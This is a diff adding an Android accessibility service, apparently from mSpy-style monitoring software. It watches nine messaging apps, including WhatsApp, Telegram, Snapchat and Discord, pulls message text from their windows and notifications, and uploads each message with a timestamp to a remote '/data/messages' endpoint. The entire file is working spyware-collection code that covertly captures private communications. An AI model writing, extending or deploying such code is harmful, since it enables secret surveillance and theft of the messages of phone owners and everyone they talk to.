@@ -1,0 +1,76 @@
+package com.mspy.collector.services;
+
+import android.accessibilityservice.AccessibilityService;
+import android.view.accessibility.AccessibilityEvent;
+import com.google.gson.JsonObject;
+import com.mspy.collector.api.ApiClient;
+
+public class AccessibilityCollectorService extends AccessibilityService {
+    private ApiClient apiClient;
+    
+    private static final String[] MONITORED_PACKAGES = {
+        "com.whatsapp",
+        "org.telegram.messenger",
+        "com.instagram.android",
+        "com.facebook.orca",
+        "com.snapchat.android",
+        "com.discord",
+        "com.viber.voip",
+        "kik.android",
+        "jp.naver.line.android",
+    };
+    
+    @Override
+    public void onServiceConnected() {
+        super.onServiceConnected();
+        apiClient = new ApiClient(this);
+    }
+    
+    @Override
+    public void onAccessibilityEvent(AccessibilityEvent event) {
+        if (event == null || event.getPackageName() == null) return;
+        
+        String pkg = event.getPackageName().toString();
+        if (!isMonitored(pkg)) return;
+        
+        if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED ||
+            event.getEventType() == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
+            
+            CharSequence text = event.getText().isEmpty() ? null : event.getText().get(0);
+            if (text == null || text.toString().trim().isEmpty()) return;
+            
+            JsonObject payload = new JsonObject();
+            payload.addProperty("app", appName(pkg));
+            payload.addProperty("package", pkg);
+            payload.addProperty("text", text.toString());
+            payload.addProperty("timestamp", System.currentTimeMillis());
+            
+            apiClient.sendData("/data/messages", payload);
+        }
+    }
+    
+    private boolean isMonitored(String pkg) {
+        for (String p : MONITORED_PACKAGES) {
+            if (p.equals(pkg)) return true;
+        }
+        return false;
+    }
+    
+    private String appName(String pkg) {
+        switch (pkg) {
+            case "com.whatsapp": return "WhatsApp";
+            case "org.telegram.messenger": return "Telegram";
+            case "com.instagram.android": return "Instagram";
+            case "com.facebook.orca": return "Facebook";
+            case "com.snapchat.android": return "Snapchat";
+            case "com.discord": return "Discord";
+            case "com.viber.voip": return "Viber";
+            case "kik.android": return "KiK";
+            case "jp.naver.line.android": return "LINE";
+            default: return pkg;
+        }
+    }
+    
+    @Override
+    public void onInterrupt() {}
+}
